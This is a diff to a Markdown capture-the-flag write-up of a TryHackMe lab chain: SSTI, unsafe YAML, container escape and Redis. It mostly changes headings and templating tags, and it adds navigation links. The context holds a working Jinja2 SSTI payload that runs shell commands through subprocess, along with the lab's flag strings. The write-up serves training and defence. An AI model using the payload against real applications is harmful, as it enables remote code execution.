@@ -1,6 +1,6 @@
 ---
-title: "TryHackMe SQ6: The Matryoshka | Advent of Cyber 2026"
-description: "Boot-to-root walkthrough covering SSTI, unsafe YAML processing, containers, Redis and Linux privilege escalation."
+title: "TryHackMe SQ6: The Matryoshka | Container Boot-to-Root"
+description: "Walk through server-side template injection, unsafe YAML processing, container boundaries and Linux privilege escalation across a segmented lab."
 permalink: /side-quests/sq6-the-matryoshka/
 tags:
   - "TryHackMe"
@@ -72,7 +72,7 @@ The main areas of investigation were:
 
 ---
 
-# 🔍 Phase 1 — Initial Reconnaissance
+## 🔍 Phase 1 — Initial Reconnaissance
 
 ## 1.1 Prepare the target
 
@@ -122,7 +122,7 @@ The following ports were relevant in the walkthrough instance. Confirm them agai
 
 ---
 
-# 🧱 Phase 2 — Flag 1: Through the First Wall
+## 🧱 Phase 2 — Flag 1: Through the First Wall
 
 **Vulnerability:** Server-Side Template Injection (SSTI)
 
@@ -132,11 +132,13 @@ The `/status` endpoint accepted a `node` parameter. The application used Jinja2 
 
 ## 2.1 Test for SSTI
 
+{% raw %}
 ```bash
 curl -G \
   --data-urlencode 'node={{7*7}}' \
   "http://$TARGET:5723/status"
 ```
+{% endraw %}
 
 A response containing `49` indicates that the expression was evaluated.
 
@@ -144,11 +146,13 @@ A response containing `49` indicates that the expression was evaluated.
 
 The template context could be used to reach Python functionality and execute a command inside the portal container.
 
+{% raw %}
 ```bash
 curl -G \
   --data-urlencode "node={{lipsum.__globals__['__builtins__']['__import__']('subprocess').check_output('cat /app/flag.txt',shell=True,text=True)}}" \
   "http://$TARGET:5723/status"
 ```
+{% endraw %}
 
 **Flag 1:**
 
@@ -176,7 +180,7 @@ This was the first major clue: the internal attack path was based on data moving
 
 ---
 
-# 🌊 Phase 3 — Flag 2: Feed the Stream and See What It Builds
+## 🌊 Phase 3 — Flag 2: Feed the Stream and See What It Builds
 
 **Vulnerabilities:** File-path manipulation and unsafe YAML deserialization.
 
@@ -327,7 +331,7 @@ THM{the_stream_compiles_what_you_feed_it}
 
 ---
 
-# 🐚 Phase 4 — Flag 3: A Shell That Isn't a Shell
+## 🐚 Phase 4 — Flag 3: A Shell That Isn't a Shell
 
 **Vulnerability:** Restricted-shell escape and SUID helper investigation.
 
@@ -420,7 +424,7 @@ A restricted shell inside one container was not the end of the investigation. Th
 
 ---
 
-# 📦 Phase 5 — Flag 4: Out of the Box
+## 📦 Phase 5 — Flag 4: Out of the Box
 
 **Vulnerability:** Unauthenticated deploy runner and host filesystem exposure.
 
@@ -492,7 +496,7 @@ This stage demonstrated the danger of exposing an unauthenticated command-execut
 
 ---
 
-# 🧩 Phase 6 — Flag 5: Past the Last Wall
+## 🧩 Phase 6 — Flag 5: Past the Last Wall
 
 **Vulnerability:** Docker socket exposure and container security-context weakness.
 
@@ -564,7 +568,7 @@ THM{root_in_a_box_is_not_root_on_the_mountain}
 
 ---
 
-# 🗝️ Phase 7 — Flag 6: The One Service Standing All Alone
+## 🗝️ Phase 7 — Flag 6: The One Service Standing All Alone
 
 **Vulnerability:** Unauthenticated Redis exposure.
 
@@ -602,7 +606,7 @@ This final finding demonstrated that not every useful service needs to be part o
 
 ---
 
-# 🚩 All Six Accepted Flags
+## 🚩 All Six Accepted Flags
 
 <details>
 <summary>🔐 Click to reveal all six flags</summary>
@@ -620,7 +624,7 @@ This final finding demonstrated that not every useful service needs to be part o
 
 ---
 
-# 🔗 Complete Attack Chain
+## 🔗 Complete Attack Chain
 
 ```text
 1. Reconnaissance
@@ -664,7 +668,7 @@ Unauthenticated side flag
 
 ---
 
-# 🧠 Key Technical Concepts Learned
+## 🧠 Key Technical Concepts Learned
 
 | Domain | Concepts |
 |---|---|
@@ -680,7 +684,7 @@ Unauthenticated side flag
 
 ---
 
-# 🛡️ SOC Analyst L1 / Blue Team Relevance
+## 🛡️ SOC Analyst L1 / Blue Team Relevance
 
 This challenge was particularly useful for understanding how an intrusion can move across multiple connected services.
 
@@ -743,7 +747,7 @@ Potential indicators:
 
 ---
 
-# 🔐 Defensive Recommendations
+## 🔐 Defensive Recommendations
 
 | Weakness | Recommended defence |
 |---|---|
@@ -760,7 +764,7 @@ Potential indicators:
 
 ---
 
-# 📚 What I Learned
+## 📚 What I Learned
 
 The biggest takeaway from SQ6 was that a system can look like ordinary infrastructure while hiding multiple weaknesses across connected services.
 
@@ -777,7 +781,7 @@ Most importantly, I learned to connect offensive findings with the defensive evi
 
 ---
 
-# 🎯 Connection to My SOC Analyst L1 Goal
+## 🎯 Connection to My SOC Analyst L1 Goal
 
 SQ6 strengthened my understanding of the following SOC-relevant skills:
 
@@ -798,7 +802,7 @@ SQ6 strengthened my understanding of the following SOC-relevant skills:
 
 ---
 
-# ✅ Completion Summary
+## ✅ Completion Summary
 
 | Metric | Result |
 |---|---:|
@@ -824,3 +828,9 @@ SQ6 strengthened my understanding of the following SOC-relevant skills:
 ---
 
 *These notes document an authorised TryHackMe learning environment. Use the described techniques only in systems where you have permission to test.*
+
+---
+
+## Related write-ups
+
+[Cypher Creek SideQuest index](../../) · [Previous SideQuest: SQ5](../sq5-silent-night/) · [Day 24 final showdown](../../day-24/) · [Next SideQuest: SQ7](../sq7-peak-404/)
